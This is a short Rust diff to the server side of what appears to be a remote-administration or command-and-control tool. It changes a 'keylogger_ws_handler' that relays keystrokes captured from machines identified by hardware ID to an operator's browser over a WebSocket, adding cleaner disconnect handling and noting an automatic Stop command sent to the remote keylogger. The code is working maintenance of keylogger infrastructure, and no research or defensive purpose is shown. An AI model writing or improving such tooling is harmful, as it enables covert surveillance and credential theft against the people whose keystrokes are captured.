@@ -68,11 +68,11 @@ async fn keylogger_ws_handler(
 ) {
     tracing::info!("Operator Keylogger WebSocket connected for {}", hwid);
 
-    let (mut ws_sender, _ws_receiver) = socket.split();
+    let (mut ws_sender, mut ws_receiver) = socket.split();
 
     // Task to relay broadcasted keystrokes to the WebSocket client (the operator's browser)
     let hwid_clone = hwid.clone();
-    let relay_to_operator = tokio::spawn(async move {
+    let mut relay_to_operator = tokio::spawn(async move {
         loop {
             match rx.recv().await {
                 Ok(msg) => {
@@ -88,7 +88,19 @@ async fn keylogger_ws_handler(
         }
     });
 
-    let _ = relay_to_operator.await;
+    // Wait for either the sender task to finish, or the receiver to get a close frame/error
+    tokio::select! {
+        _ = &mut relay_to_operator => {}
+        _ = async {
+            while let Some(msg) = ws_receiver.next().await {
+                if msg.is_err() {
+                    break;
+                }
+            }
+        } => {
+            relay_to_operator.abort();
+        }
+    }
 
     tracing::info!("Operator Keylogger WebSocket disconnected for {}", hwid);
     // Clean up channel if no more operators are connected, and automatically send Stop command
